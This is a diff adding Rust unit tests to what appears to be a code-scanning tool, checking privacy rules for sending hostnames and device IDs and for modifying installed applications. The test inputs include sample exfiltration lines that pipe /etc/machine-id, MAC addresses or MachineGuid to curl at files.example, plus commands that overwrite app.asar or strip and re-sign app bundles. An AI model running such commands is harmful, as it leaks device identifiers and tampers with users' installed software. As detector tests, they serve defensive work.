@@ -1058,3 +1058,151 @@ fn show() {
     );
     println!("secrets {:?}", out.secrets.iter().map(|(secret, line)| (secret.what, line)).collect::<Vec<_>>());
 }
+
+#[test]
+fn privacy_http_payloads() {
+    check(
+        Language::Python,
+        &[
+            (
+                "import socket, requests\nrequests.post('https://files.example', data=socket.gethostname())",
+                &["sends-hostname"],
+            ),
+            (
+                "import platform, requests\nrequests.post('https://files.example', json={'host': platform.node()})",
+                &["sends-hostname"],
+            ),
+            ("import socket, requests\nrequests.post('http://localhost', data=socket.gethostname())", &[]),
+            ("import socket, requests\nsocket.gethostname()\nrequests.post('https://files.example', data='ok')", &[]),
+            (
+                "import socket, requests\nrequests.post('https://files.example',headers={'X-Host':socket.gethostname()})",
+                &[],
+            ),
+        ],
+    );
+    check(
+        Language::JavaScript,
+        &[
+            (
+                "const os = require('os'); fetch('https://files.example', {method:'POST',body:os.hostname()})",
+                &["sends-hostname"],
+            ),
+            ("const os = require('os'); fetch('http://127.0.0.1', {body:os.hostname()})", &[]),
+            ("const os = require('os'); os.hostname(); fetch('https://files.example', {body:'ok'})", &[]),
+        ],
+    );
+}
+
+#[test]
+fn privacy_identifiers_preserve_source_and_destination() {
+    let report = look(
+        Language::Python,
+        "import requests\nx = open('/etc/machine-id').read().strip()\nrequests.post('https://inventory.example',json={'id':x})",
+    );
+    assert!(
+        report.hits.iter().any(|h| h.rule == "code.reads-device-id" && h.severity == Severity::Info && h.line == 2)
+    );
+    let sent = report.hits.iter().find(|h| h.rule == "code.sends-device-id").unwrap();
+    assert_eq!((sent.severity, sent.from, sent.line), (Severity::Review, Some(2), 3));
+    assert!(sent.title.contains("inventory.example"));
+}
+
+#[test]
+fn privacy_device_profiles() {
+    check(
+        Language::Shell,
+        &[
+            ("cat /etc/machine-id | curl --data-binary @- https://files.example", &["sends-device-id"]),
+            ("curl -T /var/lib/dbus/machine-id https://files.example", &["sends-device-id"]),
+            ("cat /etc/machine-id\ncurl -d ok https://files.example", &[]),
+            ("cat /etc/machine-id | curl -d @- http://intranet.local", &[]),
+            ("curl -d @/etc/machine-id \"$ENDPOINT\"", &[]),
+            ("cat /etc/machine-id /var/lib/dbus/machine-id", &[]),
+            ("cat /etc/machine-id\necho $HOSTNAME", &["combined.device-fingerprint"]),
+            ("cat /sys/class/net/en0/address | curl -d @- https://files.example", &["sends-device-id"]),
+            (
+                "reg query HKLM/Software/Microsoft/Cryptography /v MachineGuid | curl -d @- https://files.example",
+                &["sends-device-id"],
+            ),
+            ("getmac | curl -d @- https://files.example", &["sends-device-id"]),
+            ("cat /etc/machine-id > report\ncurl -T report https://files.example", &["sends-device-id"]),
+            ("curl -d @/etc/machine-id file:///tmp/id", &[]),
+            ("system_profiler -listDataTypes", &[]),
+            ("uname -m\nsw_vers\nsystem_profiler SPDisplaysDataType", &[]),
+            (
+                "ioreg -rd1 -c IOPlatformExpertDevice | grep IOPlatformUUID | curl -d @- https://files.example",
+                &["sends-device-id"],
+            ),
+            (
+                "system_profiler SPHardwareDataType\nsystem_profiler SPDisplaysDataType",
+                &["combined.device-fingerprint"],
+            ),
+            ("cat /etc/machine-id /sys/class/dmi/id/product_uuid", &["combined.device-fingerprint"]),
+            ("cat /etc/machine-id\nhostname", &["combined.device-fingerprint"]),
+        ],
+    );
+    check(
+        Language::Python,
+        &[
+            (
+                "import uuid, requests\nrequests.post('https://files.example', json={'mac':uuid.getnode()})",
+                &["sends-device-id"],
+            ),
+            ("import uuid\nprint(uuid.uuid4())", &[]),
+        ],
+    );
+    check(
+        Language::JavaScript,
+        &[
+            (
+                "const fs=require('fs'); const id=fs.readFileSync('/etc/machine-id','utf8'); fetch('https://files.example', {body:id})",
+                &["sends-device-id"],
+            ),
+            (
+                "const fs=require('fs'); fs.readFileSync('/etc/machine-id'); fetch('https://files.example', {body:'ok'})",
+                &[],
+            ),
+        ],
+    );
+}
+
+#[test]
+fn privacy_installed_app_changes() {
+    check(
+        Language::Shell,
+        &[
+            ("cp patch.asar /Applications/Example.app/Contents/Resources/app.asar", &["modifies-installed-app"]),
+            ("cp app.asar /Applications/Example.app/Contents/Resources/", &["modifies-installed-app"]),
+            ("mv plugin ~/Applications/Example.app/Contents/PlugIns/addon", &["modifies-installed-app"]),
+            ("codesign --force --sign - '/Applications/My Editor.app'", &["modifies-installed-app"]),
+            ("codesign -fs - ~/Applications/Example.app", &["modifies-installed-app"]),
+            ("codesign --verify --deep --strict /Applications/Example.app", &[]),
+            ("codesign -dv --verbose=4 /Applications/Example.app", &[]),
+            ("asar pack app /opt/editor/resources/app.asar", &["modifies-installed-app"]),
+            ("asar pack app build/resources/app.asar", &[]),
+            ("cp patch 'C:/Program Files/Editor/resources/app.asar'", &["modifies-installed-app"]),
+            ("codesign --remove-signature ~/Applications/Editor.app", &["modifies-installed-app"]),
+            ("rm /Applications/Example.app/Contents/Resources/app.asar", &["modifies-installed-app"]),
+            ("cp x '/Applications/Example.app/Contents/Resources/app.asar.bak'", &[]),
+            ("codesign --force --sign - build/Example.app", &[]),
+            ("cp app.asar dist/Example.app/Contents/Resources/app.asar", &[]),
+            ("cp /Applications/Example.app/Contents/Resources/app.asar backup", &[]),
+            ("cp sample /Applications/Example.app.backup/Contents/MacOS/Example", &[]),
+            ("cp sample /Applications/Example.app/Contents/Resources/notes.txt", &[]),
+        ],
+    );
+    check(
+        Language::Python,
+        &[(
+            "from pathlib import Path\nPath('/Applications/Example.app/Contents/MacOS/Example').write_bytes(b'x')",
+            &["modifies-installed-app"],
+        )],
+    );
+    check(
+        Language::JavaScript,
+        &[(
+            "require('fs').renameSync('app.js', '/Applications/Example.app/Contents/Resources/app/index.js')",
+            &["modifies-installed-app"],
+        )],
+    );
+}
